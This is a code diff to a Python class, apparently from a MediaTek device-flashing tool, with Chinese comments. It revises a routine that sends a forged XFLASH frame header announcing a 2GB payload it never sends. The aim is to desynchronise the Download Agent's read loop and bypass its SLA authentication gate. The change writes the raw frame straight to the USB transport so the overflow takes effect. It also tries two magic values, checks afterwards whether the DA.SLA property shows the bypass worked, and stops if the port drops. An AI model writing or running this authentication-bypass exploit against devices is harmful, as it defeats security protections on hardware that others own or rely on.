@@ -890,37 +890,58 @@ class DAXML(metaclass=LogBase):
 
         常量取自 miku2.dll 常量表 _SLA_OVERFLOW_ANNOUNCE：
             EF EE EE EF 01 00 00 00 FF FF FF 7F
-        拆开是一个伪造的 XFLASH 帧头（magic / type=DT_PROTOCOL_FLOW / length=0x7FFFFFFF），
-        宣告 2GB 负载但不发送，DA 侧长度记账回绕后读循环失步，错误路径没有重新武装
-        SLA 门控。settle 后回读 DA.SLA 属性确认。
+        拆开是一个 XFLASH 帧头（magic / type=DT_PROTOCOL_FLOW / length=0x7FFFFFFF）：
+        宣告 2GB 负载但不发送，DA 侧长度记账回绕后读循环失步。
 
-        刻意不改调用方控制流：成功后原样的 dummy auth 通常会被 DA 接受，
-        原有成功路径照旧；失败也只是多发 12 字节。
+        必须直接写传输层，**不能**走 self.xsend()：
+        xsend 会在外面再封一层 pack("<III", MAGIC, datatype, len(data))，
+        这 12 字节就变成"另一个帧的 payload"，DA 根本看不到 0x7FFFFFFF。
+
+        magic 先试 0xFEEEEEEF（本 DA 的 xread 自校验就用这个），
+        再试 0xEFEEEEEF（Sakura 常量字面值）。
         """
         import struct as _struct
         import time as _time
 
+        port = getattr(getattr(self, "mtk", None), "port", None)
+        write = getattr(port, "usbwrite", None)
+        if write is None:
+            self.error("SLA overflow: 拿不到 mtk.port.usbwrite，跳过")
+            return False
+
         length = 0x7FFFFFFF
         settle = 0.3
-        for magic in (0xEFEEEEEF, 0xFEEEEEEF):
+        for magic in (0xFEEEEEEF, 0xEFEEEEEF):
+            frame = _struct.pack("<III", magic, 1, length)
             self.info(
-                "SLA overflow: plant magic=0x%08X length=0x%X" % (magic, length)
+                "SLA overflow: plant magic=0x%08X length=0x%X raw=%s"
+                % (magic, length, frame.hex())
             )
             try:
-                self.xsend(_struct.pack("<III", magic, 1, length))
+                write(frame)
             except Exception as exc:
                 self.error("SLA overflow: plant failed: %s" % exc)
                 return False
             deadline = _time.monotonic() + settle
             drained = 0
+            port_dead = False
             while _time.monotonic() < deadline and drained < 64:
                 try:
                     if not self.get_response():
                         break
-                except Exception:
+                except Exception as exc:
+                    # 端口掉了就没必要再试下一个 magic
+                    self.error("SLA overflow: drain broke: %s" % exc)
+                    port_dead = True
                     break
                 drained += 1
-            self.info("SLA overflow: settle %.1fs, drained %d" % (settle, drained))
+            self.info(
+                "SLA overflow: settle %.1fs, drained %d%s"
+                % (settle, drained, ", PORT DEAD" if port_dead else "")
+            )
+            if port_dead:
+                self.error("SLA overflow: 端口已掉线，设备可能已重启，停止尝试")
+                return False
             state = "unknown"
             try:
                 data = self.get_sys_property(key="DA.SLA", length=0x200000)
